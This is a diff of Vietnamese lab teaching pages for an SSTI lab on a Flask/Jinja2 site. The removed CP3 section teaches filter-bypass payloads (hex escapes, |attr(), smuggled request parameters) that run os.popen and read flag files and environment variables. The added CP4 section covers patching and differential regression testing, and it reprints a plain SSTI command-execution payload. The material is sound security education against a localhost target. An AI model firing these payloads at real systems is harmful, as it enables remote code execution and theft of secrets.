@@ -1,198 +1,159 @@
-# CP3 — Phân tích: khi filter phản đòn, né bộ lọc blacklist
+# CP4 — Đánh giá: vá tận gốc & chứng minh đã vá
 
-> Lab: `lab01-successful-errors` · Bề mặt: ô "Xem trước bình luận" → `GET /safe-render`
-> Bloom: Phân tích (Analyze) · Thời lượng: 45–60 phút · Công cụ: Burp Repeater (hoặc `curl`)
-> Cần trước: `CP2-Apply.md` (hiểu Blind SSTI, kênh lỗi `str(e)`, chuỗi leo object tới `os`) · Tiếp theo: `CP4-Evaluate.md`
-> An toàn: Lab chỉ chạy trên `localhost` trong Docker. Flag là giả. Mọi kỹ thuật ở đây chỉ dùng trong phạm vi lab này.
-
----
-
-## Đọc trước khi làm: CP3 giải quyết gì?
-
-CP2 tấn công một endpoint ngây thơ. CP3 khó hơn: endpoint lần này có lọc. Nhiệm vụ là phân tích vì sao một blacklist chuỗi *luôn* có khe hở, rồi viết lại cùng một ý đồ tấn công sao cho không một chữ cấm nào lọt vào chuỗi bị bộ lọc quét — mà Jinja vẫn chạy đúng.
-
-Hết phần này, bạn phải tự trả lời được hai câu:
-
-1. Một blacklist từ khóa thực ra chặn được gì, và nó mù ở chỗ nào?
-2. Làm sao "cải trang" payload CP2 để filter cho qua nhưng Jinja vẫn chạy đúng?
-
-Giữ nhịp DỰ ĐOÁN → THỬ → GIẢI THÍCH: mỗi bước, tự đoán server trả gì trước khi đọc đáp án.
-
-> Tiêu chí đạt CP3: giải thích được mỗi mẹo né phá đúng chữ cấm nào (ánh xạ), và tách được *tín hiệu phía tấn công quan sát được* (phản hồi HTTP) khỏi *dữ liệu nền chuẩn* (vị trí flag thật). Phần ánh xạ quan trọng hơn payload.
+> Lab: `lab01-successful-errors` · Bản vá: `defense/app.py` (giữ nguyên UI MangaVerse)
+> Bloom: Đánh giá (Evaluate) · Thời lượng: 40–60 phút · Công cụ: Burp Repeater (hoặc `curl`) + `./script.sh`
+> Cần trước: `CP3-Analyze.md` — và còn giữ request rò `FLAG{SSTI_BASIC...}` trên `/render` (đọc `flag_task2`) từ CP2 trong Repeater, vì bằng chứng đối chứng ở đây dựa trên chính request đó.
+> An toàn: Lab chỉ chạy trên `localhost` trong Docker. Flag là giả. Phần differential không phụ thuộc giá trị cờ cụ thể — chỉ cần victim rò, defense im.
 
 ---
 
-## Màn 0 — Chuẩn bị
+## Nhắc lại: ta đang vá cái gì?
 
-Vẫn là site MangaVerse, nhưng lần này vào trang chi tiết một truyện và tìm ô "Xem trước bình luận". Bật Burp, để Proxy history ghi traffic. Bấm "Xem trước" một bình luận bất kỳ — trong history hiện một endpoint mới:
+Trước khi vá, phải gọi tên rõ ba điều kiện đã khiến CP2 + CP3 khai thác được. Bản vá sẽ nhắm vào từng cái:
 
-```http
-GET /safe-render?content=... HTTP/1.1
-Host: localhost:5000
-```
+1. Input bị thực thi như template. `render_template_string(content)` coi chính chuỗi người dùng là template Jinja2 → mọi `{{...}}` được đánh giá (SSTI).
+2. Lỗi bị phun ra client. `return f'<pre>Error: {str(e)}</pre>', 500` biến exception thành kênh rò — đây là thứ khiến "blind" trở thành "đọc được" (oracle `[].index(<data>)` nhét dữ liệu vào `ValueError`).
+3. Blacklist lọc kiểu liệt kê. Bộ lọc quét chuỗi thô nên bị né bằng hex + tuồn tham số (CP3).
 
-Chuột phải → Send to Repeater (`Ctrl+R`). Đây là sàn đấu của cả CP3.
+Hết CP4, bạn phải tự trả lời được hai câu:
+
+1. Mỗi thay đổi trong bản vá đóng đúng mắt xích nào trong ba điều kiện trên?
+2. Vì sao bằng chứng differential (cùng request: victim rò / defense im) thuyết phục hơn việc đọc code?
 
 ---
 
-## Câu hỏi 1 — Endpoint này "có lọc". Nó chặn được gì?
+## Câu hỏi 1 — Vá thế nào cho đúng gốc (không phải thêm từ vào blacklist)?
 
-Ở CP2, payload dạng `config...__globals__['os']` rò được ngay trên `/render`. Thử một payload có chứa `os`/`_` ở đây:
+Bản vá nằm ở `defense/app.py`, giữ nguyên giao diện MangaVerse, chỉ đổi cách xử lý input. Có ba lớp — hãy hiểu mỗi lớp đóng mắt xích nào.
 
-Trong Repeater, đặt một payload CP2 bất kỳ (ví dụ đọc `id`) rồi Send.
-
-> Bạn dự đoán gì?
-> Nếu `/safe-render` cũng ngây thơ như `/render`, ta lại thấy `500` rò dữ liệu. Nếu nó *có phòng thủ*, phản hồi sẽ khác.
-
-Kết quả: `403` với `Blocked: Suspicious content detected!`. Có một lớp lọc chặn ta lại.
-
-Mở `victim/app.py`, xem `/safe-render` lọc kiểu gì:
+### Lớp 1 — Không render input như template (đóng gốc SSTI)
 
 ```python
-blacklist = ['_', 'os', 'system', 'popen', 'eval', 'exec',
-             'import', 'class', 'subclasses', 'globals']
-if any(b in content.lower() for b in blacklist):
-    return '<h3>Blocked: Suspicious content detected!</h3>', 403
-result = render_template_string(content)          # nếu lọt filter → vẫn SSTI như CP2
+# victim  — LỖ HỔNG
+result = render_template_string(content)   # coi CHÍNH chuỗi user LÀ template → thực thi {{...}}
+
+# defense — ĐÃ VÁ
+return render_template('render.html', content=content)   # content là DỮ LIỆU chèn vào template tĩnh
 ```
 
-Đọc kỹ dòng lọc, nó chỉ làm đúng một việc: hạ `content` về chữ thường rồi tìm chuỗi con thô. Nếu `content` chứa chuỗi `os`, `globals`, `popen`, hay dấu `_`... thì chặn.
+`render_template_string(content)` biến chuỗi người dùng thành template. Còn `render_template('render.html', content=content)` nạp một template tĩnh có sẵn trong file; `content` chỉ là biến được chèn vào và tự động escape. Không còn chỗ nào để `{{...}}` của attacker được đánh giá. Lớp này đóng SSTI cho cả `/render` (CP2) lẫn `/safe-render` (CP3) cùng lúc → cắt điều kiện 1. Đây là fix gốc rễ.
 
-> Điểm mù nằm ngay đây. Bộ lọc quét chuỗi thô mà người dùng gửi lên. Nhưng chuỗi thô ta gửi và chuỗi mà Jinja2 thực sự chạy không nhất thiết giống nhau — Jinja còn phải *giải mã* các escape trước khi chạy. Nếu ta viết `os` theo một cách mà bộ lọc đọc ra "không phải os" nhưng Jinja lại hiểu là `os`, thì filter cho qua còn code vẫn chạy. Filter và trình thông dịch bất đồng về "chuỗi này thực ra là gì" — đó chính là khe hở.
->
-> (Ghi nhớ ý này: đây đúng là một *parser differential* thu nhỏ — cùng một input, hai thành phần diễn giải khác nhau. Ta sẽ gặp lại nó ở Lab 10.)
+### Lớp 2 — Không phun exception ra response (đóng kênh lỗi)
 
-> Kết luận Câu hỏi 1: blacklist chỉ quét chuỗi con thô đã lowercased. Nó không hiểu ngữ nghĩa, không giải mã escape. Nhiệm vụ Câu hỏi 2: viết payload sao cho chuỗi thô sạch chữ cấm, nhưng sau khi Jinja giải mã thì vẫn là payload CP2.
+```python
+# victim  — LỖ HỔNG
+except Exception as e:
+    return f'<pre>Error: {str(e)}</pre>', 500    # str(e) đẩy dữ liệu ra client
 
----
-
-## Câu hỏi 2 — Viết lại payload CP2 sao cho không dính một chữ cấm nào
-
-Đây là phần đáng giá nhất. Ta không "tìm payload mới" — ta cải trang payload CP2. Cách làm là soi từng chữ cấm và hỏi: *"chữ này chặn mắt xích nào của CP2, và né bằng gì?"*
-
-Nhắc lại chuỗi CP2: `config.__class__.__init__.__globals__['os'].popen(...)`. Blacklist giết nó ở đâu?
-
-- `_` bị cấm → không viết được `__class__`, `__init__`, `__globals__` (toàn dấu `_`).
-- `os`, `globals`, `class`, `popen` bị cấm → không viết literal các tên này.
-
-Vậy ta cần hai mẹo, mỗi mẹo hóa giải một loại chặn:
-
-### Mẹo 1 — Đổi từ "chấm thuộc tính" sang filter `|attr("tên")`
-
-Trong Jinja, `object.thuoc_tinh` viết tương đương là `object|attr("thuoc_tinh")`. Khác biệt sống còn: ở dạng `|attr(...)`, tên thuộc tính là một chuỗi — mà chuỗi thì ta *mã hóa* được. Ở dạng chấm, tên thuộc tính là cú pháp cứng, không giấu đi đâu được.
-
-> Vì sao đổi cú pháp lại cứu được ta?
-> `lipsum.__globals__` bắt buộc gõ `__globals__` với dấu `_` → dính filter ngay. `lipsum|attr("__globals__")` biến `__globals__` thành giá trị chuỗi — và giá trị chuỗi thì có thể viết bằng escape hex để qua mắt bộ quét. Cú pháp `|attr()` chính là thứ mở đường cho Mẹo 2.
-
-### Mẹo 2 — Viết tên cấm bằng escape hex `\xNN`
-
-Trong chuỗi Python/Jinja, `\x5f` nghĩa là byte `0x5f` = ký tự `_`, còn `\x6f` = `o`. Điều quan trọng: Jinja chỉ giải mã các escape này *khi chạy*, tức là SAU khi bộ lọc đã quét xong chuỗi thô.
-
-Nên ta viết:
-
-| Muốn Jinja hiểu | Viết trong payload | Bộ lọc thấy gì | Có dính blacklist? |
-| --- | --- | --- | --- |
-| `__globals__` | `"\x5f\x5fgl\x6fbals\x5f\x5f"` | các ký tự `\ x 5 f ...` — không có `_`, chữ `o` bị thay bằng `\x6f` nên không thành chuỗi `globals` | Không |
-| `os` | `"\x6fs"` | `\ x 6 f s` — không có chuỗi `os` | Không |
-| `popen` | `"p\x6fpen"` | `p \ x 6 f p e n` — không có chuỗi `popen` | Không |
-
-Nói cách khác: bộ lọc nhìn thấy `\x6f`, còn trình thông dịch nhìn thấy `o`. Chúng bất đồng, và ta khai thác đúng chỗ bất đồng đó.
-
-### Ghép lại — đọc lại flag SSTI của CP2, nhưng qua bộ lọc
-
-Ta dùng `lipsum` thay cho `config` làm điểm xuất phát. `lipsum` là một *hàm* toàn cục của Jinja, nên `lipsum|attr("__globals__")` chạm thẳng tới globals của module — ngắn hơn chuỗi `config.__class__.__init__` của CP2.
-
-Một chi tiết nữa: đường dẫn `/app/secret/flag_task2.txt` cũng chứa `_` → phải hex hóa cả nó: `flag\x5ftask2.txt`.
-
-Payload hoàn chỉnh (URL-encode phần `content` bằng `Ctrl+U`):
-
-```http
-GET /safe-render?content={{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("p\x6fpen")("cat /app/secret/flag\x5ftask2.txt")|attr("read")()) }} HTTP/1.1
-Host: localhost:5000
+# defense — ĐÃ VÁ
+except Exception as e:
+    logger.error('render error | ip=%s | content=%r | err=%s',
+                 request.remote_addr, content, str(e))   # chi tiết vào LOG nội bộ
+    return '<pre>500 Internal Server Error</pre>', 500    # client chỉ thấy lỗi chung chung
 ```
 
-Đọc payload này như một câu: *"lấy `lipsum`, mở `__globals__`, `.get("os")` ra module os, `.popen("cat …flag_task2.txt")`, `.read()`; bọc tất cả trong `[].index(...)` để ép `ValueError` nhét kết quả vào body 500"* — đúng bộ khung CP2, chỉ khoác áo ngụy trang.
+Vẫn cần lớp này dù đã có lớp 1, vì phòng thủ theo tầng. Oracle CP2/CP3 chỉ rò được nhờ `str(e)` in nguyên `ValueError: '<data>' is not in list` vào body. Đẩy chi tiết vào log, trả 500 chung chung, thì dù còn sót một lỗ SSTI nào khác, kênh "successful errors" cũng đã tắt — attacker gây được lỗi nhưng lỗi không mang dữ liệu ra nữa → cắt điều kiện 2.
 
-> Bạn dự đoán gì? `content` giờ sạch chữ cấm → filter cho qua; Jinja giải mã hex → chạy đúng như CP2 → `[].index` ép lỗi.
+### Lớp 3 — Bỏ blacklist, tắt debug
 
-Kết quả: `500`, body rò `FLAG{SSTI_BASIC_...}` — chính cờ task2 của CP2, nhưng lần này lấy được *xuyên qua* bộ lọc. Đây là bằng chứng bộ lọc đã bị vượt.
+```python
+# victim  — LỖ HỔNG
+blacklist = ['_', 'os', 'system', ...]
+if any(b in content.lower() for b in blacklist): return '...', 403
+app.run(..., debug=True)      # lộ traceback Werkzeug
 
-> Fallback `curl`:
-> ```bash
-> curl -sG "http://localhost:5000/safe-render" \
->   --data-urlencode 'content={{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("p\x6fpen")("cat /app/secret/flag\x5ftask2.txt")|attr("read")()) }}'
-> ```
-
-> Kết luận Câu hỏi 2: blacklist thua vì nó chặn *hình dạng chữ*, không chặn *ý nghĩa*. Ta né bằng hai mẹo — đổi sang `|attr()` rồi hex hóa mọi tên/đường-dẫn cấm — mỗi mẹo phá đúng một loại chặn.
-
----
-
-## Bài tập mở rộng (tùy chọn) — Đọc `FLAG_TASK4` qua tham số phụ
-
-> Phần này không bắt buộc để đạt CP3; nó là bài bonus, khớp với "bài tập mở rộng" trong báo cáo (đọc `FLAG_TASK4` mà không dùng ký tự `_` tường minh). Cờ `FLAG_TASK4` là biến môi trường runtime của victim (không plant ra file như task2/task3), tự chấm qua `/check/task4` (không nằm trong cổng hồi quy tự động).
-
-Payload trên nhét đường dẫn thẳng vào `content`. Nhưng nếu giá trị nhạy cảm là tên có chứa `_` (như `FLAG_TASK4`) và ta muốn giữ `content` tuyệt đối sạch, có một mẹo thứ ba:
-
-### Mẹo 3 — Tuồn giá trị cấm qua một tham số khác
-
-Gửi tên `FLAG_TASK4` qua một tham số URL thứ hai `&key=FLAG_TASK4`, rồi trong payload dùng `request.args.key` để đọc lại ở phía server.
-
-> Vì sao mẹo này ăn? Bộ lọc chỉ soi `content`. Tham số `key` nằm ngoài tầm quét. Payload trong `content` hoàn toàn sạch chữ cấm; cái tên nhạy cảm được "giao hàng" qua cửa sau và chỉ ráp lại bên trong server khi chạy. Bài học rộng hơn hex: bộ lọc chặn một đường thì dữ liệu đi đường khác.
-
-Payload hoàn chỉnh (giữ `&key=FLAG_TASK4` ngoài phần encode):
-
-```http
-GET /safe-render?content={{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}&key=FLAG_TASK4 HTTP/1.1
-Host: localhost:5000
+# defense — ĐÃ VÁ
+return render_template('safe_render.html', content=content)   # xử lý như dữ liệu, KHÔNG blacklist
+app.run(..., port=5001, debug=False)                          # không lộ traceback
 ```
 
-Kết quả: `500`, body rò `FLAG{BYPASS_F1lt3r_...}`. Tự kiểm tùy chọn: `GET /check/task4?flag=FLAG{BYPASS_F1lt3r_...}` → `✅ CORRECT — task4: +25đ`.
+Đây là chỗ dễ hiểu lầm nhất, đọc kỹ. Lớp 3 không phải "đổi blacklist thành whitelist từ khóa". Whitelist từ khóa cho phép vẫn là trò liệt kê vô vọng y hệt blacklist, chỉ đảo chiều. Thứ thật sự cứu ta là xóa hẳn bề mặt thực thi: một khi lớp 1 đã coi input là dữ liệu chứ không phải template, thì chẳng còn từ khóa nguy hiểm nào để mà lọc — nên blacklist trở nên thừa và bị bỏ đi. `debug=False` chỉ là dọn nốt: chặn traceback Werkzeug phòng khi có lỗi khác. Bài học: đừng đi tìm "danh sách từ cấm hoàn hảo"; hãy hỏi tại sao input của user lại được đem đi thực thi ngay từ đầu, rồi cắt đúng chỗ đó.
 
-> Fallback `curl`:
-> ```bash
-> curl -sG "http://localhost:5000/safe-render" \
->   --data-urlencode 'content={{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}' \
->   --data-urlencode 'key=FLAG_TASK4'
-> ```
+### Mỗi lớp đóng mắt xích nào
 
----
+| Lớp vá | Mắt xích bị cắt |
+| --- | --- |
+| Lớp 1 · `render_template` | `content` thành dữ liệu → triệt tiêu SSTI (điều kiện 1, CP2 + CP3) |
+| Lớp 2 · lỗi chung chung + log | Đóng kênh lỗi → oracle `ValueError` không nhét được gì ra (điều kiện 2) |
+| Lớp 3 · bỏ blacklist + `debug=False` | Loại bộ lọc luôn-bị-né; không lộ traceback (điều kiện 3) |
 
-## Bài nộp (CP3)
+Thử bỏ hẳn lớp 3 đi — chỉ cần "không render template" cộng "lỗi chung chung" là chuỗi khai thác đã chết, dù blacklist không còn. Ba lớp cộng lại là phòng thủ theo tầng, nhưng trọng tâm là cắt gốc (lớp 1 + 2), không phải vá mép.
 
-Nộp ảnh Burp Repeater — cùng một bề mặt `/safe-render` cho thấy `403` (payload thô bị chặn) → `500` rò `FLAG{SSTI_BASIC...}` (payload ngụy trang lọt qua bộ lọc). Kèm đoạn giải thích "tại sao" (3–4 câu): blacklist chỉ quét `content` thô nên đổi sang `|attr()` + hex hóa `os`/`popen`/`__globals__`/đường-dẫn là đủ né; và tách rõ *tín hiệu quan sát được* (403 vs 500) khỏi *vị trí flag thật*.
-
-> Tiêu chí chấm: một bài chép đúng payload bypass nhưng không chỉ ra được mỗi mẹo né phá chữ cấm nào thì chưa đạt. Phần *ánh xạ* quan trọng hơn payload. Phần `FLAG_TASK4` là bonus, không tính vào tiêu chí đạt.
-
-> Chuẩn bị cho CP4: bằng chứng "đã vá" ở CP4 dùng request SSTI `/render` của CP2 (đọc `flag_task2`) làm mũi tấn công đối chứng — hãy còn giữ request đó trong Repeater. (Request bypass `/safe-render` ở trên có thể dùng làm đối chứng *phụ*, tùy chọn.)
+Chốt Câu hỏi 1: bản vá không chạy theo trò "cấm thêm từ". Nó xóa hai điều kiện tiên quyết — input bị thực thi, và lỗi bị phun ra — nên cùng payload CP2/CP3 trở nên vô hại.
 
 ---
 
-## Câu hỏi thảo luận (CP3)
+## Câu hỏi 2 — Chứng minh đã vá: cùng một request, hai kết quả
 
-1. Vì sao blacklist gần như luôn thua "không nhận template / xử lý input as data"? Kể ra ít nhất 3 hướng bypass khác ngoài hex (gợi ý: unicode, nối chuỗi trong Jinja, ký tự lạ, đổi filter).
-2. Chi tiết hơn về "parser differential" ở Câu hỏi 1: bộ lọc và Jinja bất đồng về nghĩa của `\x6f`. Còn thành phần nào khác trong một hệ thực tế (WAF, gateway, proxy) cũng có thể bất đồng kiểu này? (nối sang Lab 10)
+Điểm mấu chốt về phương pháp: "đọc code thấy đã sửa" không phải là bằng chứng. Bằng chứng thuyết phục là differential — lấy đúng request đã rò ở victim gửi sang bản vá và cho thấy nó không còn rò. Ta dùng request SSTI `/render` của CP2 (đọc `flag_task2`) làm mũi tấn công đối chứng — cũng chính là mũi mà cổng hồi quy tự động kiểm (`errorLeaked` = ssti + rce).
+
+Victim (`:5000`) và defense (`:5001`) dùng chung compose project nên không chạy đồng thời — dựng `secure` sẽ hạ `:5000`. Vì vậy làm nối tiếp:
+
+```bash
+# 1) Trên victim (:5000): Send lại request /render SSTI trong Repeater → 500 RÒ FLAG{SSTI_BASIC...}
+./script.sh secure         # 2) dựng bản vá → http://localhost:5001/  (:5000 lúc này tắt)
+```
+
+Trong Repeater, lấy đúng request đó (`/render?content={{ [].index(config.__class__.__init__.__globals__['os'].popen('cat /app/secret/flag_task2.txt').read()) }}`), đổi Host/cổng sang `localhost:5001` → Send:
+
+- `:5000` (victim) → `500`, body chứa `FLAG{SSTI_BASIC...}` → rò.
+- `:5001` (defense) → `200` (nội dung đã escape) hoặc `500` chung chung → không có flag → chặn.
+
+Đối chứng phụ (tùy chọn): gửi lại cả request bypass `/safe-render` của CP3 sang `:5001` — cũng im. Cùng một kết luận qua bề mặt có lọc, củng cố rằng lớp 1 đóng SSTI cho cả hai route.
+
+> Lưu ý — đây là chỗ Hội đồng dễ chọc. Khi đổi cổng, bạn đã thay đổi nhiều hơn một biến: không chỉ code khác, mà cả cổng, có thể cả cấu hình. Người hoài nghi sẽ hỏi: biết đâu `:5001` im vì lý do môi trường, chứ không phải nhờ bản vá? Để bằng chứng chặt chẽ, hãy nói rõ trong báo cáo rằng hai build chỉ khác nhau ở mã ứng dụng — cùng base image, cùng dữ liệu mẫu, chỉ `app.py` đổi. Có vậy mới quy được sự khác biệt hành vi về đúng nguyên nhân là bản vá, đúng tinh thần "phân biệt vá gốc với che triệu chứng".
+
+Muốn xem tự động, không cần thao tác Burp tay:
+
+```bash
+./script.sh run-secure   # evidence/secure/summary.json: mọi verdict = false (không rò)
+./script.sh regress      # dựng cả hai tuần tự, assert: victim rò + defense chặn → pass:true
+./script.sh check        # node --test: detector + assert tĩnh
+```
+
+`regress` mạnh hơn cả hai lần Send tay vì nó khẳng định đồng thời hai vế: bản lỗi phải rò, và bản vá phải im. Nếu ai đó sau này vô tình thêm lại `str(e)` hoặc `render_template_string`, vế "defense chặn" sẽ gãy và gate báo đỏ. Đây là lưới an toàn chống hồi quy.
+
+Chốt Câu hỏi 2: differential biến "tôi tin là đã vá" thành "cùng một mũi tấn công, victim thủng còn defense đỡ được" — quan sát được, lặp lại được, và tự động hóa được.
 
 ---
 
-## Phụ lục A — Cheat-sheet tra cứu nhanh
+## Bài nộp (CP4)
 
-*Bảng để tra khi làm, không phải để đọc theo trình tự.*
+Nộp đủ hai bằng chứng:
 
-### A.1 — Bản đồ né: mỗi chữ cấm ↔ mỗi mẹo
+1. Ảnh differential — cùng request SSTI `/render` của CP2 (đọc `flag_task2`), gửi `:5000` (rò `FLAG{SSTI_BASIC...}`) so với `:5001` (không rò).
+2. Output `./script.sh regress` hiển thị `pass: true`.
 
-| Chữ cấm giết mắt xích | Mắt xích CP2 bị chặn | Mẹo né |
+Kèm đoạn giải thích "tại sao" (4–5 câu): bản vá đóng lỗ tại nguồn (render dữ liệu thay vì template, lỗi chung chung) nên cùng payload trở nên vô hại; mỗi lớp cắt đúng một điều kiện trong ba điều kiện đã nêu; và khi báo cáo differential, nêu rõ hai build chỉ khác ở mã.
+
+Tiêu chí chấm: một bài chỉ "đọc diff thấy đã sửa" mà không có bằng chứng differential, và không ánh xạ mỗi lớp vá với mỗi mắt xích, thì chưa đạt. Chứng minh quan trọng hơn mô tả.
+
+---
+
+## Câu hỏi thảo luận (CP4)
+
+1. Trả lỗi chung chung + ghi log nội bộ đánh đổi điều gì về khả năng debug của lập trình viên? Làm sao dung hòa (gợi ý: request-id tương quan giữa client và log)?
+2. Regression gate ngăn được kiểu hồi quy nào nếu ai đó vô tình thêm lại `str(e)` hay `render_template_string`? Gate sẽ đỏ ở vế nào — "victim rò" hay "defense chặn"?
+3. Nếu chỉ áp Lớp 2 (lỗi chung chung) mà quên Lớp 1 (vẫn render template), hệ còn khai thác được không? Attacker mất/được gì? (gợi ý: còn kênh timing / side-channel nào không?)
+
+---
+
+## Phụ lục A — Tra cứu nhanh
+
+### A.1 — Ba lớp vá và mắt xích bị cắt
+
+| Lớp | Thay đổi | Cắt mắt xích |
 | --- | --- | --- |
-| `_` | `__globals__`, `__class__`, `__init__`, đường dẫn `flag_task2` | filter `\|attr("...")` + hex `\x5f` cho mỗi `_` |
-| `globals` | `.__globals__` | hex hóa chữ `o`: `gl\x6fbals` → không thành chuỗi `globals` |
-| `os` | `.get("os")` | viết `"\x6fs"` → không thành chuỗi `os` |
-| `popen` | `.popen(...)` | viết `"p\x6fpen"` → không thành chuỗi `popen` |
-| `class` | `.__class__` | dùng `lipsum` (hàm global) → khỏi cần `__class__` |
-| (bonus) giá trị `FLAG_TASK4` (có `_`) | tham số đọc env | tuồn qua `&key=FLAG_TASK4`, đọc bằng `request.args.key` |
+| 1 | `render_template_string` → `render_template` | input thành dữ liệu → hết SSTI (đk 1) |
+| 2 | `str(e)` ra body → log + `500` chung chung | hết kênh lỗi → oracle vô dụng (đk 2) |
+| 3 | bỏ blacklist, `debug=False` | hết trò lọc-bị-né, hết traceback (đk 3) |
 
-### A.2 — Cơ chế hex qua mặt bộ lọc
+### A.2 — Lệnh kiểm chứng
 
-| Ai xử lý chuỗi | Thấy gì | Lúc nào |
-| --- | --- | --- |
-| Blacklist (`content.lower()`) | các ký tự thô `\ x 6 f` — không có `os`/`popen`/`globals`/`_` | trước, khi request vừa tới |
-| Jinja2 (khi render) | đã giải mã: `o`, `_` → thành `os`, `popen`, `__globals__` | sau, lúc chạy template |
-| ⇒ Khe hở | hai bên bất đồng về "chuỗi này là gì" | parser differential |
+| Lệnh | Ý nghĩa |
+| --- | --- |
+| `./script.sh run` | victim → `errorLeaked: true` (đã rò) |
+| `./script.sh secure` | dựng bản vá `:5001` (hạ `:5000`) |
+| `./script.sh run-secure` | defense → mọi verdict `false` (không rò) |
+| `./script.sh regress` | assert victim-rò và defense-chặn → `pass: true` |
+| `./script.sh check` | unit test: detector + assert tĩnh |
